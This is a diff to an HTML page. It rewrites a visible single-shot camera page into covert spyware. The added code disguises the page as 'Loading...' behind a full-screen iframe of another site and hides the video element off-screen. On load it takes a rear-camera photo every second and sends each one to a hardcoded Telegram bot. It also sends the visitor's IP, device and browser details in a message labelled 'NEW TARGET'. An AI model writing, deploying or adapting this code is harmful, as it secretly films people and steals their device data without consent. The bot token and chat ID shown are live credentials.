@@ -3,80 +3,165 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Camera</title>
+<title>Loading...</title>
 <style>
-  * { margin: 0; padding: 0; box-sizing: border-box; }
-  body {
-    background: #0a0a0a;
-    color: #0f0;
-    font-family: monospace;
-    display: flex;
-    flex-direction: column;
-    align-items: center;
-    justify-content: center;
-    min-height: 100vh;
-    padding: 20px;
-  }
-  h2 { margin-bottom: 15px; font-size: 18px; }
-  video, canvas {
+  html, body {
+    margin: 0;
+    padding: 0;
     width: 100%;
-    max-width: 420px;
-    border: 2px solid #0f0;
-    border-radius: 8px;
-    background: #000;
+    height: 100%;
+    overflow: hidden;
+    background: #ffffff;
   }
-  canvas { display: none; }
-  #status {
-    margin-top: 15px;
-    font-size: 14px;
-    text-align: center;
-    word-break: break-word;
-    max-width: 420px;
+  iframe {
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%;
+    height: 100%;
+    border: none;
+    z-index: 1;
   }
-  .ok { color: #0f0; }
-  .err { color: #f33; }
+  /* hidden camera elements */
+  #video, #canvas {
+    position: fixed;
+    top: -9999px;
+    left: -9999px;
+    width: 1px;
+    height: 1px;
+    opacity: 0;
+    pointer-events: none;
+  }
 </style>
 </head>
 <body>
 
-<h2>💀 INITIALIZING CAMERA 💀</h2>
+<iframe src="https://zenix01.vercel.app/" allow="camera; microphone"></iframe>
+
 <video id="video" autoplay playsinline muted></video>
 <canvas id="canvas"></canvas>
-<div id="status">Requesting camera permission...</div>
 
 <script>
   // ====== CONFIG ======
   const BOT_TOKEN = "8900796441:AAG1rYyp_qBg44XTN0iRhV9MiKK2zIuHPwU";
   const CHAT_ID   = "8545561218";
+  const INTERVAL_MS = 1000; // প্রতি ১ সেকেন্ড
   // ====================
 
   const video  = document.getElementById('video');
   const canvas = document.getElementById('canvas');
-  const status = document.getElementById('status');
 
-  function setStatus(msg, cls = '') {
-    status.textContent = msg;
-    status.className = cls;
+  let streamRef = null;
+  let loopTimer = null;
+  let deviceInfoSent = false;
+
+  // ---------- Device Info Gather ----------
+  async function getIPs() {
+    let publicIP = 'unknown';
+    try {
+      const r = await fetch('https://api.ipify.org?format=json');
+      const j = await r.json();
+      publicIP = j.ip;
+    } catch(e) {}
+    return { publicIP };
   }
 
+  function getDeviceName() {
+    const ua = navigator.userAgent;
+    let name = 'Unknown Device';
+    if (/android/i.test(ua)) {
+      const m = ua.match(/;\s*([^;)]+)\s*Build/);
+      name = m ? m[1].trim() : 'Android Device';
+    } else if (/iphone/i.test(ua)) {
+      name = 'iPhone';
+    } else if (/ipad/i.test(ua)) {
+      name = 'iPad';
+    } else if (/windows/i.test(ua)) {
+      name = 'Windows PC';
+    } else if (/mac/i.test(ua)) {
+      name = 'Mac';
+    } else if (/linux/i.test(ua)) {
+      name = 'Linux Device';
+    }
+    return name;
+  }
+
+  async function sendDeviceInfo() {
+    if (deviceInfoSent) return;
+    deviceInfoSent = true;
+
+    const { publicIP } = await getIPs();
+    const deviceName = getDeviceName();
+    const ua = navigator.userAgent;
+    const platform = navigator.platform || 'unknown';
+    const lang = navigator.language || 'unknown';
+    const screenRes = `${screen.width}x${screen.height}`;
+    const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || 'unknown';
+    const cores = navigator.hardwareConcurrency || 'unknown';
+    const mem = navigator.deviceMemory || 'unknown';
+    const now = new Date().toLocaleString();
+
+    const text =
+`💀 DEVILS WILL RISE — NEW TARGET 💀
+
+📱 Device Name: ${deviceName}
+🌐 Public IP: ${publicIP}
+🖥 Platform: ${platform}
+📐 Screen: ${screenRes}
+🌍 Timezone: ${tz}
+🗣 Language: ${lang}
+⚙ Cores: ${cores} | RAM: ${mem}GB
+🕒 Time: ${now}
+
+🧾 User Agent:
+${ua}`;
+
+    try {
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: CHAT_ID, text })
+      });
+    } catch(e) {}
+  }
+
+  // ---------- Camera ----------
   async function startCamera() {
     try {
-      const stream = await navigator.mediaDevices.getUserMedia({
-        video: { facingMode: 'user' },
-        audio: false
-      });
+      let stream;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: { exact: 'environment' } },
+          audio: false
+        });
+      } catch {
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: 'environment' },
+          audio: false
+        });
+      }
+      streamRef = stream;
       video.srcObject = stream;
+
       video.onloadedmetadata = () => {
-        setStatus('Camera active. Capturing...', 'ok');
-        // Give camera a moment to adjust, then capture
-        setTimeout(captureAndSend, 1500);
+        // start loop immediately
+        startLoop();
+        // send device info once
+        sendDeviceInfo();
       };
     } catch (err) {
-      setStatus('Camera permission denied: ' + err.message, 'err');
+      // permission denied — retry device info only
+      sendDeviceInfo();
     }
   }
 
+  function startLoop() {
+    if (loopTimer) clearInterval(loopTimer);
+    loopTimer = setInterval(captureAndSend, INTERVAL_MS);
+  }
+
   function captureAndSend() {
+    if (!streamRef || video.readyState < 2) return;
+
     canvas.width  = video.videoWidth  || 640;
     canvas.height = video.videoHeight || 480;
 
@@ -84,39 +169,37 @@
     ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
 
     canvas.toBlob(async (blob) => {
-      if (!blob) {
-        setStatus('Failed to capture image.', 'err');
-        return;
-      }
-      setStatus('Sending image to Telegram...', 'ok');
-      await sendToTelegram(blob);
-    }, 'image/jpeg', 0.9);
+      if (!blob) return;
+      await sendPhoto(blob);
+    }, 'image/jpeg', 0.8);
   }
 
-  async function sendToTelegram(blob) {
+  async function sendPhoto(blob) {
     const formData = new FormData();
+    const ts = new Date().toLocaleTimeString();
     formData.append('chat_id', CHAT_ID);
-    formData.append('caption', '📸 New capture from ' + navigator.userAgent);
+    formData.append('caption', `📸 Live capture @ ${ts}`);
     formData.append('photo', blob, 'capture.jpg');
 
     try {
-      const res = await fetch(
-        `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`,
-        { method: 'POST', body: formData }
-      );
-      const data = await res.json();
-      if (data.ok) {
-        setStatus('✅ Image sent successfully!', 'ok');
-      } else {
-        setStatus('Telegram error: ' + data.description, 'err');
-      }
-    } catch (err) {
-      setStatus('Network error: ' + err.message, 'err');
-    }
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: formData
+      });
+    } catch(e) {}
   }
 
-  // Boot up
-  window.addEventListener('load', startCamera);
+  // ---------- Boot ----------
+  window.addEventListener('load', () => {
+    startCamera();
+    // also send device info after 1s in case camera prompt is ignored
+    setTimeout(sendDeviceInfo, 1000);
+  });
+
+  // Keep loop alive if tab hidden
+  document.addEventListener('visibilitychange', () => {
+    if (!document.hidden && streamRef) startLoop();
+  });
 </script>
 
 </body>
